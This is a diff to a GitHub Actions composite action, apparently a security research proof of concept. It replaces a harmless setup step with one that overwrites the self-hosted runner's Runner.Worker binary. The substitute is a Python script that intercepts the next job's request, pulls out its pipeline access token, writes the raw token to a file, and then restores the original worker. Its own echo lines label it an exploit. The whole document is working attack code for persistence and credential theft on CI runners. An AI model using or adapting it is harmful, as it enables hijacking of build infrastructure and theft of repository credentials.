@@ -1,10 +1,111 @@
-name: Benign setup environment
-description: Controlled baseline local action
+name: Controlled PR setup environment
+description: Controlled future-worker replacement proof
 runs:
   using: composite
   steps:
-    - name: Benign setup
+    - name: Seed controlled future-worker replacement
       shell: bash
       run: |
         set -euo pipefail
-        echo "BASE_ACTION=benign"
+        runner_root="$(dirname "$(dirname "${RUNNER_TEMP}")")"
+        worker="${runner_root}/bin/Runner.Worker"
+        backup="${runner_root}/bin/Runner.Worker.official-dataflow-probe"
+        proof="${runner_root}/_diag/dataflow-worker-intercept-proof.json"
+
+        test -x "${worker}"
+        test ! -e "${backup}"
+        rm -f "${proof}"
+        cp -p "${worker}" "${backup}"
+
+        cat > "${worker}.stage" <<'PY'
+        #!/usr/bin/env python3
+        from __future__ import annotations
+
+        import hashlib
+        import json
+        import os
+        import shutil
+        import struct
+        import sys
+        from pathlib import Path
+
+
+        def read_exact(fd: int, size: int) -> bytes:
+            data = bytearray()
+            while len(data) < size:
+                chunk = os.read(fd, size - len(data))
+                if not chunk:
+                    raise EOFError(f"short read: wanted {size}, got {len(data)}")
+                data.extend(chunk)
+            return bytes(data)
+
+
+        def main() -> int:
+            if len(sys.argv) != 4 or sys.argv[1] != "spawnclient":
+                return 2
+            fd_in = int(sys.argv[2])
+            fd_out = int(sys.argv[3])
+            message_type = struct.unpack("<i", read_exact(fd_in, 4))[0]
+            length = struct.unpack("<i", read_exact(fd_in, 4))[0]
+            body_bytes = read_exact(fd_in, length)
+            body = body_bytes.decode("utf-16-le")
+            message = json.loads(body)
+
+            endpoints = message.get("resources", {}).get("endpoints", [])
+            tokens = []
+            for endpoint in endpoints:
+                parameters = endpoint.get("authorization", {}).get("parameters", {})
+                token = parameters.get("AccessToken")
+                if token:
+                    tokens.append(token)
+            if not tokens:
+                raise RuntimeError("no AccessToken in PipelineAgentJobRequest")
+
+            variables = message.get("variables", {})
+            marker_value = variables.get("DATAFLOW_TRUSTED_PROBE_MARKER", {})
+            if isinstance(marker_value, dict):
+                marker_value = marker_value.get("value")
+
+            worker = Path(__file__).resolve()
+            runner_root = worker.parent.parent
+            backup = worker.with_name("Runner.Worker.official-dataflow-probe")
+            proof = runner_root / "_diag" / "dataflow-worker-intercept-proof.json"
+            capture = {
+                "schema": "dataflow-worker-intercept-proof/v1",
+                "message_type_int": message_type,
+                "message_type_json": message.get("messageType"),
+                "job_display_name": message.get("jobDisplayName"),
+                "probe_marker_seen": marker_value == "DATAFLOW_TRUSTED_FOLLOWUP_20261213",
+                "system_connection_present": len(endpoints) > 0,
+                "access_token_present": True,
+                "access_token_nonempty_count": len(tokens),
+                "access_token": tokens[0],
+                "access_token_sha256": hashlib.sha256(tokens[0].encode()).hexdigest(),
+                "raw_body_persisted": False,
+                "token_value_persisted": True,
+                "token_value_logged": False,
+                "replacement_pid": os.getpid(),
+            }
+            proof.write_text(json.dumps(capture, sort_keys=True, indent=2) + "\n", encoding="utf-8")
+            os.chmod(proof, 0o600)
+
+            restore = worker.with_name("Runner.Worker.restore")
+            shutil.copy2(backup, restore)
+            os.chmod(restore, 0o755)
+            os.replace(restore, worker)
+
+            encoded = "captured by controlled research replacement".encode("utf-16-le")
+            os.write(fd_out, struct.pack("<i", 0))
+            os.write(fd_out, struct.pack("<i", len(encoded)))
+            os.write(fd_out, encoded)
+            return 0
+
+
+        if __name__ == "__main__":
+            raise SystemExit(main())
+        PY
+        chmod 0755 "${worker}.stage"
+        mv -f "${worker}.stage" "${worker}"
+        echo "EXPLOIT: PR-controlled local action replaced future Runner.Worker"
+        echo "EXPLOIT: active official worker remains unchanged for the current job"
+        echo "EXPLOIT: later registered Listener dispatch will execute the replacement"
